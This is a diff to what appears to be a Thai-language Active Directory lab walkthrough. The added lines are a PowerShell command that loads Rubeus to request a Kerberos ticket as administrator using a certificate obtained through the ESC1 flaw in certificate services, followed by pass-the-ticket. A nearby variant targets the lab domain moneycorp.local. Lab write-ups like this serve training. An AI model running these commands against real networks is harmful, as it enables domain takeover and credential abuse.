@@ -66,6 +66,10 @@ openssl pkcs12 -in C:\AD\Tools\esc1.pem -keyex -CSP "Microsoft Enhanced Cryptogr
 **ขั้นที่ 4 — เอา Certificate ไปแลก Kerberos Ticket**
 
 ```powershell
+C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args asktgt /user:administrator /certificate:C:\AD\Tools\esc1.pfx /password:123456 /ptt
+```
+
+```powershell
 C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args asktgt /user:moneycorp.local\administrator /dc:mcorp-dc.moneycorp.local /certificate:C:\AD\Tools\esc1.pfx /password:123456 /ptt
 ```
 
